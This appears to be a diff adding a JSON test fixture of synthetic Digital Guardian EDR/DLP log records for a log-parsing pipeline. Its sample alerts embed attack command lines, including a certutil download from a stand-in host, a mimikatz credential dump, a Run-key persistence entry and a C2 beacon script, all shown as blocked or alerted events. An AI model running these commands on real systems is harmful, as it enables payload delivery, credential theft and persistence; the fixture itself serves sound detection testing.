@@ -1,0 +1,25 @@
+{
+  "id": "digitalguardian_edr",
+  "category": "gsec_w8_edr_xdr_av",
+  "vendor": "Digital Guardian EDR",
+  "description": "Google SecOps [DIGITALGUARDIAN_EDR] (KV) — Digital Guardian EDR/DLP key-value wire records for process, credential, and exfiltration alerts",
+  "expected_format": "kv",
+  "expected_class_uids": [
+    2004,
+    1007
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "device.hostname",
+    "process.name"
+  ],
+  "samples": [
+    "timestamp=\"2026-11-14T15:35:11Z\" dg_event_type=\"Process Start\" dg_severity=\"High\" computer_name=\"WKS-RD-088\" src_ip=\"10.25.8.88\" dg_user=\"CORP\\t.nguyen\" process_name=\"certutil.exe\" process_path=\"C:\\Windows\\System32\\certutil.exe\" cmd_line=\"certutil -urlcache -split -f http://cdn.maltest.example/payload.bin\" parent_process=\"cmd.exe\" file_sha256=\"2693888a64b1a90ca13e7a45e1854dfe385afccb17bff35eab345c977cbeeb0a\" dg_alert_name=\"LOLBin Download Detected\" dg_action=\"Blocked\" dg_policy=\"EDR-LOLBin-Block\"",
+    "timestamp=\"2026-11-14T15:42:28Z\" dg_event_type=\"File Exfiltration\" dg_severity=\"Critical\" computer_name=\"WKS-FIN-051\" src_ip=\"10.24.5.51\" dg_user=\"CORP\\k.patel\" process_name=\"chrome.exe\" process_path=\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" cmd_line=\"chrome.exe --upload q4_earnings_draft.xlsx\" parent_process=\"explorer.exe\" file_sha256=\"b650365cf1b99e1fc6f9729aae19f1557d167a5005f24a62f3024f95f6aaac71\" dg_alert_name=\"Sensitive File Upload to Personal Cloud\" dg_action=\"Blocked\" dg_policy=\"DLP-Cloud-Upload\"",
+    "timestamp=\"2026-11-14T15:50:19Z\" dg_event_type=\"Memory Access\" dg_severity=\"Critical\" computer_name=\"WKS-IT-029\" src_ip=\"10.10.2.29\" dg_user=\"CORP\\r.jones\" process_name=\"mimikatz.exe\" process_path=\"C:\\Users\\Public\\mimikatz.exe\" cmd_line=\"mimikatz.exe sekurlsa::logonpasswords exit\" parent_process=\"powershell.exe\" file_sha256=\"b9111f4f4c788f0e018e45b2bd2a2d5ec32dde9304e68a901966db5a2105c255\" dg_alert_name=\"Credential Harvesting Tool Execution\" dg_action=\"Terminated\" dg_policy=\"EDR-Cred-Theft\"",
+    "timestamp=\"2026-11-14T15:58:04Z\" dg_event_type=\"USB Copy\" dg_severity=\"High\" computer_name=\"WKS-ENG-044\" src_ip=\"10.20.4.44\" dg_user=\"CORP\\j.wilson\" process_name=\"explorer.exe\" process_path=\"C:\\Windows\\explorer.exe\" cmd_line=\"copy design_specs_v9.dwg E:\\\" parent_process=\"userinit.exe\" file_sha256=\"da9877b3e3824f61ae664695bfdab877d0ecbb457a4742711e4c40aec369f47c\" dg_alert_name=\"Classified IP Copy to Removable USB\" dg_action=\"Blocked\" dg_policy=\"DLP-USB-Restrict\"",
+    "timestamp=\"2026-11-14T16:06:37Z\" dg_event_type=\"Script Execution\" dg_severity=\"High\" computer_name=\"WKS-HR-012\" src_ip=\"10.22.1.12\" dg_user=\"CORP\\a.scott\" process_name=\"wscript.exe\" process_path=\"C:\\Windows\\System32\\wscript.exe\" cmd_line=\"wscript.exe C:\\Users\\a.scott\\Downloads\\resume_macro.js\" parent_process=\"outlook.exe\" file_sha256=\"a96dff3debb40af7668a532c499790fb04ef44a922e272a07628ccda553c4656\" dg_alert_name=\"Email Attachment Script Launch\" dg_action=\"Blocked\" dg_policy=\"EDR-Script-Shield\"",
+    "timestamp=\"2026-11-14T16:14:52Z\" dg_event_type=\"Registry Write\" dg_severity=\"Medium\" computer_name=\"WKS-OPS-033\" src_ip=\"10.21.3.33\" dg_user=\"CORP\\m.davis\" process_name=\"reg.exe\" process_path=\"C:\\Windows\\System32\\reg.exe\" cmd_line=\"reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Sync /d C:\\Temp\\sync.exe\" parent_process=\"cmd.exe\" file_sha256=\"bb7cae29d637c34ad4c8f858813517bdf04304a4740d7c70731e8157f3abbbe9\" dg_alert_name=\"Autorun Persistence Modification\" dg_action=\"Alerted\" dg_policy=\"EDR-Persistence\"",
+    "timestamp=\"2026-11-14T16:22:15Z\" dg_event_type=\"Network Connect\" dg_severity=\"High\" computer_name=\"SRV-APP-12\" src_ip=\"10.30.1.12\" dg_user=\"CORP\\svc_etl\" process_name=\"python.exe\" process_path=\"C:\\Python312\\python.exe\" cmd_line=\"python.exe C:\\Scripts\\beacon.py 198.51.100.205\" parent_process=\"cmd.exe\" file_sha256=\"7269cfae6e49025312246617b94efdb3ed8808da76f59165430456355735d3c3\" dg_alert_name=\"Suspicious Outbound C2 Socket\" dg_action=\"Blocked\" dg_policy=\"EDR-Network-C2\""
+  ]
+}
